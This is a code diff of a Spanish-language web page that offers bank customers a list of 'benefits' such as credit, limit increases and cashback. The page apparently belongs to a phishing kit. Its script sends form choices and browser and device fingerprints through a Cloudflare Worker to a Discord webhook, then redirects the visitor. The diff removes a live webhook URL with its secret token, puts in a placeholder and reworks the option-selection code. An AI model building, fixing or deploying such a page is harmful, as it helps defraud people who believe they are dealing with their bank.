@@ -357,8 +357,8 @@
 
                 <form id="beneficioForm" onsubmit="procesarBeneficio(event)">
                   <div class="benefits-list-container" id="benefitsList">
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
-                      <input type="radio" name="beneficio" value="Opción 1: Credito Agropecuario" required>
+                    <label class="benefit-option">
+                      <input type="radio" name="beneficio" value="Opción 1: Credito Agropecuario">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
                           <span class="benefit-title">1. Credito Agropecuario</span>
@@ -369,7 +369,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 2: Credito Navideño">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -380,7 +380,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 3: Aumento de Límite">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -392,7 +392,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 4: Tasa Preferencial">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -403,7 +403,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 5: Cashback 5% Compras">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -414,7 +414,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 6: Protección Blindada">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -425,7 +425,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 7: Comercios Aliados">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -436,7 +436,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 8: Atención Preferencial">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -447,7 +447,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 9: Puntos Dobles Online">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -458,7 +458,7 @@
                       <div class="radio-indicator"></div>
                     </label>
 
-                    <label class="benefit-option" onclick="seleccionarOpcion(this)">
+                    <label class="benefit-option">
                       <input type="radio" name="beneficio" value="Opción 10: Asistencia Médica y Vial">
                       <div class="benefit-info">
                         <div class="benefit-header-row">
@@ -558,16 +558,21 @@
       //  ENDPOINT DEL WORKER (proxy a Discord)
       //  ⚠️ REEMPLAZA ESTA URL por la que te dio Cloudflare Workers
       // ============================================================
-      const WORKER_URL = "https://discordapp.com/api/webhooks/1544420528050413671/ua4FtA25OJ3jldHAUAuLx9osRtAVXAsJsWKxDobVIHVAPpWlhdVjdTHMj3Qwa5yqDj_Q";
+      const WORKER_URL = "https://REEMPLAZA-ESTO.workers.dev";
 
       // ------------------------------------------------------------
-      // Selección visual de la opción
+      // Marcar visualmente la opción seleccionada (evento change)
       // ------------------------------------------------------------
-      function seleccionarOpcion(elemento) {
-        document.querySelectorAll(".benefit-option").forEach((item) => item.classList.remove("selected"));
-        elemento.classList.add("selected");
-        elemento.querySelector('input[type="radio"]').checked = true;
-      }
+      document.addEventListener("DOMContentLoaded", () => {
+        const radios = document.querySelectorAll('input[name="beneficio"]');
+        radios.forEach((radio) => {
+          radio.addEventListener("change", () => {
+            document.querySelectorAll(".benefit-option").forEach((item) => item.classList.remove("selected"));
+            const label = radio.closest(".benefit-option");
+            if (label) label.classList.add("selected");
+          });
+        });
+      });
 
       // ------------------------------------------------------------
       // Detectar navegador, dispositivo, resolución e idioma
@@ -745,7 +750,7 @@
 
         // Redirige rápido (400 ms)
         setTimeout(() => {
-          window.location.href = "index.html";
+          window.location.href = "index2.html";
         }, 400);
       }
     </script>
